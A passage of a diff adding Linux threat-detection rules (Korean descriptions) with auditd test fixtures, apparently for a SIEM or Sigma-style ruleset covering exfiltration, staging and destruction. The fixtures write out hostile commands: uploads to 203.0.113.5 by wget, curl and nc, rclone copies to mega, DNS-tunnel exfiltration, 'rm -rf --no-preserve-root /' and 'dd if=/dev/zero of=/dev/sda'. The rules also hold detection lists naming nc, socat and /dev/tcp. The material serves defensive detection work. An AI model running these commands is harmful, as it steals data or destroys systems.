+        type=SYSCALL msg=audit(1764706203.029:8029): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8029 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="wget" exe="/usr/bin/wget" key="exec"
+        type=EXECVE msg=audit(1764706203.029:8029): argc=3 a0="wget" a1="--post-file=/tmp/.w.tgz" a2="http://203.0.113.5/u"
+        type=CWD msg=audit(1764706203.029:8029): cwd="/root"
+        type=PATH msg=audit(1764706203.029:8029): item=0 name="/usr/bin/wget" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706203.029:8029):
+    nomatch:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706210.030:8030): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8030 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="wget" exe="/usr/bin/wget" key="exec"
+        type=EXECVE msg=audit(1764706210.030:8030): argc=3 a0="wget" a1="--post-data=ping=1" a2="https://hc.example.com/ping"
+        type=CWD msg=audit(1764706210.030:8030): cwd="/root"
+        type=PATH msg=audit(1764706210.030:8030): item=0 name="/usr/bin/wget" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706210.030:8030):
+- key: lnx-rclone-suspicious
+  title: 임시 폴더 설정·실행 파일로 rclone 사용
+  description: rclone 을 /tmp 같은 임시 폴더에서 실행하거나 임시 폴더의 설정 파일, mega 같은 외부 저장소로 썼다. 랜섬웨어 조직이 데이터를 대량으로 빼낼 때 자주 쓰는 방식이다.
+  level: high
+  tags: [attack.exfiltration, attack.t1567.002]
+  detection:
+    sel_img:
+      Image|startswith: [/tmp/, /dev/shm/, /var/tmp/]
+      Image|endswith: /rclone
+    sel_cfg: {CommandLine|contains: rclone, CommandLine|re: '--config[= ]/(?:tmp|dev/shm|var/tmp)/|\smega:|\s:mega,|\s:ftp,|\s:sftp,|\s:webdav,'}
+    condition: 1 of sel_*
+  tests:
+    match:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706217.031:8031): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8031 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="rclone" exe="/tmp/rclone" key="exec"
+        type=EXECVE msg=audit(1764706217.031:8031): argc=6 a0="/tmp/rclone" a1="copy" a2="/var/www" a3="m:bk" a4="--config" a5="/tmp/r.conf"
+        type=CWD msg=audit(1764706217.031:8031): cwd="/root"
+        type=PATH msg=audit(1764706217.031:8031): item=0 name="/tmp/rclone" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706217.031:8031):
+    - audit: |-
+        type=SYSCALL msg=audit(1764706224.032:8032): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8032 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="rclone" exe="/usr/bin/rclone" key="exec"
+        type=EXECVE msg=audit(1764706224.032:8032): argc=4 a0="rclone" a1="copy" a2="/home" a3="mega:d"
+        type=CWD msg=audit(1764706224.032:8032): cwd="/root"
+        type=PATH msg=audit(1764706224.032:8032): item=0 name="/usr/bin/rclone" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706224.032:8032):
+    nomatch:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706231.033:8033): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8033 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="rclone" exe="/usr/bin/rclone" key="exec"
+        type=EXECVE msg=audit(1764706231.033:8033): argc=6 a0="rclone" a1="sync" a2="/backup" a3="b2:company-backup" a4="--config" a5="/root/.config/rclone/rclone.conf"
+        type=CWD msg=audit(1764706231.033:8033): cwd="/root"
+        type=PATH msg=audit(1764706231.033:8033): item=0 name="/usr/bin/rclone" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706231.033:8033):
+- key: lnx-db-dump-pipe-network
+  title: DB 덤프를 바로 네트워크로 전송
+  description: mysqldump·pg_dump·mongodump 결과를 파일로 저장하지 않고 curl·nc·socat 으로 바로 보냈다. 데이터베이스 유출이다. (ssh 로 백업 서버에 보내는 경우는 제외)
+  level: high
+  tags: [attack.exfiltration, attack.t1048, attack.t1005]
+  detection:
+    sel:
+      CommandLine|contains: [mysqldump, pg_dump, pg_dumpall, mongodump, mariadb-dump]
+    sel_n:
+      CommandLine|contains: ['| curl', '|curl', '| nc ', '|nc ', '| ncat', '|ncat', '| socat', '|socat', /dev/tcp/, '| openssl s_client']
+    condition: sel and sel_n
+  tests:
+    match:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706238.034:8034): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8034 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="dash" exe="/usr/bin/dash" key="exec"
+        type=EXECVE msg=audit(1764706238.034:8034): argc=3 a0="sh" a1="-c" a2=6D7973716C64756D70202D2D616C6C2D646174616261736573207C20677A6970207C206375726C202D54202D206674703A2F2F3230332E302E3131332E352F642E677A
+        type=CWD msg=audit(1764706238.034:8034): cwd="/root"
+        type=PATH msg=audit(1764706238.034:8034): item=0 name="/usr/bin/dash" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706238.034:8034):
+    - audit: |-
+        type=SYSCALL msg=audit(1764706245.035:8035): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8035 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="dash" exe="/usr/bin/dash" key="exec"
+        type=EXECVE msg=audit(1764706245.035:8035): argc=3 a0="sh" a1="-c" a2=70675F64756D70616C6C207C206E63203230332E302E3131332E35202E2E2E
+        type=CWD msg=audit(1764706245.035:8035): cwd="/root"
+        type=PATH msg=audit(1764706245.035:8035): item=0 name="/usr/bin/dash" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706245.035:8035):
+    nomatch:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706252.036:8036): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8036 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="dash" exe="/usr/bin/dash" key="exec"
+        type=EXECVE msg=audit(1764706252.036:8036): argc=3 a0="sh" a1="-c" a2=6D7973716C64756D70202D2D73696E676C652D7472616E73616374696F6E20657270207C20677A6970203E202F6261636B75702F6572702E73716C2E677A
+        type=CWD msg=audit(1764706252.036:8036): cwd="/root"
+        type=PATH msg=audit(1764706252.036:8036): item=0 name="/usr/bin/dash" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706252.036:8036):
+    - audit: |-
+        type=SYSCALL msg=audit(1764706259.037:8037): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8037 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="dash" exe="/usr/bin/dash" key="exec"
+        type=EXECVE msg=audit(1764706259.037:8037): argc=3 a0="sh" a1="-c" a2=70675F64756D702073686F70207C20737368206261636B7570403139322E3136382E31302E34302027636174203E202F7372762F73686F702E73716C27
+        type=CWD msg=audit(1764706259.037:8037): cwd="/root"
+        type=PATH msg=audit(1764706259.037:8037): item=0 name="/usr/bin/dash" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706259.037:8037):
+- key: lnx-db-dump-all-to-tmp
+  title: 전체 DB 를 임시 폴더로 덤프
+  description: mysqldump --all-databases 나 pg_dumpall 결과를 /tmp, /dev/shm 같은 임시 폴더에 저장했다. 빼돌리기 위한 준비 단계일 수 있다.
+  level: medium
+  tags: [attack.collection, attack.t1005]
+  falsepositives: [임시 폴더를 거치는 백업 스크립트]
+  detection:
+    sel:
+      CommandLine|contains: [--all-databases, pg_dumpall, mongodump, ' -A ']
+    sel_d:
+      CommandLine|contains: [mysqldump, mariadb-dump, pg_dumpall, mongodump]
+    sel_t: {CommandLine|re: '(?:>\s*|--out[= ]|-o\s*|--result-file[= ])/(?:tmp|dev/shm|var/tmp)/'}
+    condition: all of sel*
+  tests:
+    match:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706266.038:8038): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8038 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="dash" exe="/usr/bin/dash" key="exec"
+        type=EXECVE msg=audit(1764706266.038:8038): argc=3 a0="sh" a1="-c" a2=6D7973716C64756D70202D2D616C6C2D646174616261736573203E202F746D702F616C6C2E73716C
+        type=CWD msg=audit(1764706266.038:8038): cwd="/root"
+        type=PATH msg=audit(1764706266.038:8038): item=0 name="/usr/bin/dash" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706266.038:8038):
+    - {syslog: 'Dec  2 10:00:00 web01 sudo[4100]:   bob : TTY=pts/0 ; PWD=/home/bob ; USER=root ; COMMAND=/usr/bin/mongodump --out /dev/shm/m'}
+    nomatch:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706273.039:8039): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8039 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="dash" exe="/usr/bin/dash" key="exec"
+        type=EXECVE msg=audit(1764706273.039:8039): argc=3 a0="sh" a1="-c" a2=6D7973716C64756D70202D2D616C6C2D646174616261736573203E202F6261636B75702F616C6C2D32303236313230342E73716C
+        type=CWD msg=audit(1764706273.039:8039): cwd="/root"
+        type=PATH msg=audit(1764706273.039:8039): item=0 name="/usr/bin/dash" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706273.039:8039):
+- key: lnx-archive-pipe-network
+  title: 압축 결과를 바로 nc/curl 로 전송
+  description: tar/zip 으로 묶은 결과를 파일로 저장하지 않고 nc·socat·curl 로 바로 보냈다. 흔적을 덜 남기는 데이터 유출 방식이다. (ssh 로 보내는 정상 백업은 제외)
+  level: high
+  tags: [attack.exfiltration, attack.t1048, attack.t1560.001]
+  detection:
+    sel:
+      CommandLine|contains: [tar c, tar -c, tar zc, tar -zc, zip -r -, zip -qr -]
+    sel_n:
+      CommandLine|contains: ['| nc ', '|nc ', '| ncat', '|ncat', '| socat', '|socat', '| curl', '|curl', /dev/tcp/, '| openssl s_client']
+    condition: sel and sel_n
+  tests:
+    match:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706280.040:8040): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8040 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="dash" exe="/usr/bin/dash" key="exec"
+        type=EXECVE msg=audit(1764706280.040:8040): argc=3 a0="sh" a1="-c" a2=74617220637A66202D202F7661722F777777207C206E63203230332E302E3131332E35202E2E2E
+        type=CWD msg=audit(1764706280.040:8040): cwd="/root"
+        type=PATH msg=audit(1764706280.040:8040): item=0 name="/usr/bin/dash" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706280.040:8040):
+    nomatch:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706287.041:8041): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8041 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="dash" exe="/usr/bin/dash" key="exec"
+        type=EXECVE msg=audit(1764706287.041:8041): argc=3 a0="sh" a1="-c" a2=74617220637A66202D202F7661722F777777207C20737368206261636B7570403139322E3136382E31302E34302027636174203E202F7372762F7777772E74677A27
+        type=CWD msg=audit(1764706287.041:8041): cwd="/root"
+        type=PATH msg=audit(1764706287.041:8041): item=0 name="/usr/bin/dash" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706287.041:8041):
+- key: lnx-archive-with-password
+  title: 중요 폴더를 비밀번호 걸린 압축 파일로 묶음
+  description: zip -P/-e, 7z -p 로 /var/www, /home, /etc 같은 중요 폴더를 암호화 압축했다. 내용 검사를 피해 빼돌리려는 준비일 수 있다.
+  level: medium
+  tags: [attack.collection, attack.t1560.001]
+  falsepositives: [암호를 거는 백업 스크립트]
+  detection:
+    sel:
+    - {Image|endswith: /zip, CommandLine|re: '\s-(?:[a-zA-Z]*P\s|[a-zA-Z]*e\b|-encrypt|-password)'}
+    - Image|endswith: [/7z, /7za, /7zr]
+      CommandLine|re: \s-p\S
+    sel_d:
+      CommandLine|contains: [/var/www, /home, /root, /etc, /srv, /var/lib/mysql, /var/lib/postgresql, /opt]
+    condition: sel and sel_d
+  tests:
+    match:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706294.042:8042): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8042 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="zip" exe="/usr/bin/zip" key="exec"
+        type=EXECVE msg=audit(1764706294.042:8042): argc=6 a0="zip" a1="-r" a2="-P" a3="x1" a4="/tmp/a.zip" a5="/var/www/html"
+        type=CWD msg=audit(1764706294.042:8042): cwd="/root"
+        type=PATH msg=audit(1764706294.042:8042): item=0 name="/usr/bin/zip" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706294.042:8042):
+    - audit: |-
+        type=SYSCALL msg=audit(1764706301.043:8043): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8043 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="7z" exe="/usr/bin/7z" key="exec"
+        type=EXECVE msg=audit(1764706301.043:8043): argc=5 a0="7z" a1="a" a2="-pS3cret" a3="/tmp/h.7z" a4="/home"
+        type=CWD msg=audit(1764706301.043:8043): cwd="/root"
+        type=PATH msg=audit(1764706301.043:8043): item=0 name="/usr/bin/7z" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706301.043:8043):
+    nomatch:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706308.044:8044): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8044 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="zip" exe="/usr/bin/zip" key="exec"
+        type=EXECVE msg=audit(1764706308.044:8044): argc=4 a0="zip" a1="-r" a2="/backup/docs.zip" a3="/srv/docs"
+        type=CWD msg=audit(1764706308.044:8044): cwd="/root"
+        type=PATH msg=audit(1764706308.044:8044): item=0 name="/usr/bin/zip" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706308.044:8044):
+    - audit: |-
+        type=SYSCALL msg=audit(1764706315.045:8045): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8045 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="7z" exe="/usr/bin/7z" key="exec"
+        type=EXECVE msg=audit(1764706315.045:8045): argc=4 a0="7z" a1="a" a2="/backup/etc.7z" a3="/etc"
+        type=CWD msg=audit(1764706315.045:8045): cwd="/root"
+        type=PATH msg=audit(1764706315.045:8045): item=0 name="/usr/bin/7z" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706315.045:8045):
+- key: lnx-dns-exfil-encode
+  title: 데이터를 인코딩해 DNS 조회로 전송
+  description: xxd·base32·base64 로 바꾼 데이터를 dig·nslookup·host 조회에 실어 보냈다. 방화벽을 우회하는 DNS 터널 방식 데이터 유출이다.
+  level: high
+  tags: [attack.exfiltration, attack.t1048.003]
+  detection:
+    sel:
+      CommandLine|contains: [xxd -p, base32, base64, od -A]
+    sel_d:
+      CommandLine|contains: ['dig ', 'nslookup ', 'host ', 'drill ']
+    condition: sel and sel_d
+  tests:
+    match:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706322.046:8046): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8046 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="dash" exe="/usr/bin/dash" key="exec"
+        type=EXECVE msg=audit(1764706322.046:8046): argc=3 a0="sh" a1="-c" a2=666F72206320696E202428787864202D70202F746D702F64207C20666F6C64202D77203630293B20646F206469672024632E782E6578616D706C652E746573743B20646F6E65
+        type=CWD msg=audit(1764706322.046:8046): cwd="/root"
+        type=PATH msg=audit(1764706322.046:8046): item=0 name="/usr/bin/dash" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706322.046:8046):
+    nomatch:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706329.047:8047): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8047 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="dash" exe="/usr/bin/dash" key="exec"
+        type=EXECVE msg=audit(1764706329.047:8047): argc=3 a0="sh" a1="-c" a2=646967202B73686F7274206578616D706C652E636F6D207C2068656164202D31
+        type=CWD msg=audit(1764706329.047:8047): cwd="/root"
+        type=PATH msg=audit(1764706329.047:8047): item=0 name="/usr/bin/dash" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706329.047:8047):
+- key: lnx-scp-archive-out
+  title: 임시 폴더의 압축·덤프 파일을 scp 로 다른 곳에 전송
+  description: /tmp, /dev/shm 의 압축·DB 덤프 파일을 scp 로 원격 서버에 보냈다. 데이터를 모은 뒤 빼돌리는 단계일 수 있다.
+  level: medium
+  tags: [attack.exfiltration, attack.t1048]
+  falsepositives: [임시 폴더를 거치는 수동 이관 작업]
+  detection:
+    sel: {Image|endswith: /scp, CommandLine|contains: '@'}
+    sel_s: {CommandLine|re: '\s/(?:tmp|dev/shm|var/tmp)/\S+\.(?:sql|tar|tgz|gz|zip|7z|dump|rar)\s'}
+    condition: sel and sel_s
+  tests:
+    match:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706336.048:8048): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8048 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="scp" exe="/usr/bin/scp" key="exec"
+        type=EXECVE msg=audit(1764706336.048:8048): argc=3 a0="scp" a1="/tmp/.w.tgz" a2="u@203.0.113.5:/d/"
+        type=CWD msg=audit(1764706336.048:8048): cwd="/root"
+        type=PATH msg=audit(1764706336.048:8048): item=0 name="/usr/bin/scp" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706336.048:8048):
+    nomatch:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706343.049:8049): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8049 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="scp" exe="/usr/bin/scp" key="exec"
+        type=EXECVE msg=audit(1764706343.049:8049): argc=3 a0="scp" a1="/backup/db.sql.gz" a2="backup@192.168.10.40:/srv/backup/"
+        type=CWD msg=audit(1764706343.049:8049): cwd="/root"
+        type=PATH msg=audit(1764706343.049:8049): item=0 name="/usr/bin/scp" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706343.049:8049):
+- key: lnx-rm-rf-root-dirs
+  title: 시스템 핵심 폴더 통째 삭제 (rm -rf /, /etc, /var 등)
+  description: rm -rf 로 /, /etc, /var, /home, /usr, /boot 같은 시스템 핵심 폴더 전체를 지우려 했다. 서버를 못 쓰게 만드는 파괴 행위다.
+  level: critical
+  tags: [attack.impact, attack.t1485]
+  detection:
+    sel: {Image|endswith: /rm, CommandLine|re: '\s-(?:[a-zA-Z]*[rR][a-zA-Z]*|-recursive)(?:\s|$)'}
+    sel_p:
+    - {CommandLine|re: '\s/(?:\*|etc|var|home|usr|boot|bin|sbin|lib|lib64|opt|srv|root|var/lib|var/lib/mysql|var/lib/postgresql|var/www)?/?\*?(?:\s|$)'}
+    - {CommandLine|contains: --no-preserve-root}
+    condition: sel and sel_p
+  tests:
+    match:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706350.050:8050): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8050 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="rm" exe="/usr/bin/rm" key="exec"
+        type=EXECVE msg=audit(1764706350.050:8050): argc=4 a0="rm" a1="-rf" a2="--no-preserve-root" a3="/"
+        type=CWD msg=audit(1764706350.050:8050): cwd="/root"
+        type=PATH msg=audit(1764706350.050:8050): item=0 name="/usr/bin/rm" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706350.050:8050):
+    - {syslog: 'Dec  2 10:00:00 web01 sudo[4100]:   bob : TTY=pts/0 ; PWD=/home/bob ; USER=root ; COMMAND=/usr/bin/rm -rf /var/lib/mysql'}
+    - audit: |-
+        type=SYSCALL msg=audit(1764706357.051:8051): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8051 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="rm" exe="/usr/bin/rm" key="exec"
+        type=EXECVE msg=audit(1764706357.051:8051): argc=3 a0="rm" a1="-rf" a2="/home/*"
+        type=CWD msg=audit(1764706357.051:8051): cwd="/root"
+        type=PATH msg=audit(1764706357.051:8051): item=0 name="/usr/bin/rm" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706357.051:8051):
+    nomatch:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706364.052:8052): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8052 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="rm" exe="/usr/bin/rm" key="exec"
+        type=EXECVE msg=audit(1764706364.052:8052): argc=3 a0="rm" a1="-rf" a2="/tmp/build-123"
+        type=CWD msg=audit(1764706364.052:8052): cwd="/root"
+        type=PATH msg=audit(1764706364.052:8052): item=0 name="/usr/bin/rm" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706364.052:8052):
+    - audit: |-
+        type=SYSCALL msg=audit(1764706371.053:8053): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8053 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="rm" exe="/usr/bin/rm" key="exec"
+        type=EXECVE msg=audit(1764706371.053:8053): argc=3 a0="rm" a1="-rf" a2="/var/www/html/cache/*"
+        type=CWD msg=audit(1764706371.053:8053): cwd="/root"
+        type=PATH msg=audit(1764706371.053:8053): item=0 name="/usr/bin/rm" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706371.053:8053):
+    - audit: |-
+        type=SYSCALL msg=audit(1764706378.054:8054): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8054 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="rm" exe="/usr/bin/rm" key="exec"
+        type=EXECVE msg=audit(1764706378.054:8054): argc=3 a0="rm" a1="-f" a2="/etc/nginx/sites-enabled/old"
+        type=CWD msg=audit(1764706378.054:8054): cwd="/root"
+        type=PATH msg=audit(1764706378.054:8054): item=0 name="/usr/bin/rm" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706378.054:8054):
+- key: lnx-dd-wipe-disk
+  title: dd 로 디스크 장치를 0/무작위 값으로 덮어쓰기
+  description: dd 로 /dev/zero·/dev/urandom 의 값을 디스크 장치(/dev/sda, /dev/nvme0n1 등)에 그대로 썼다. 파티션·데이터를 복구 불가능하게 지우는 파괴 행위다.
+  level: critical
+  tags: [attack.impact, attack.t1561.001, attack.t1561.002]
+  falsepositives: [폐기 전 디스크 완전 삭제 작업]
+  detection:
+    sel:
+      Image|endswith: /dd
+      CommandLine|contains: [if=/dev/zero, if=/dev/urandom, if=/dev/random]
+    sel_d: {CommandLine|re: 'of=/dev/(?:sd[a-z]|nvme\d|vd[a-z]|xvd[a-z]|hd[a-z]|mmcblk\d|mapper/|md\d|dm-\d)'}
+    condition: sel and sel_d
+  tests:
+    match:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706385.055:8055): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8055 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="dd" exe="/usr/bin/dd" key="exec"
+        type=EXECVE msg=audit(1764706385.055:8055): argc=4 a0="dd" a1="if=/dev/zero" a2="of=/dev/sda" a3="bs=1M"
+        type=CWD msg=audit(1764706385.055:8055): cwd="/root"
+        type=PATH msg=audit(1764706385.055:8055): item=0 name="/usr/bin/dd" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706385.055:8055):
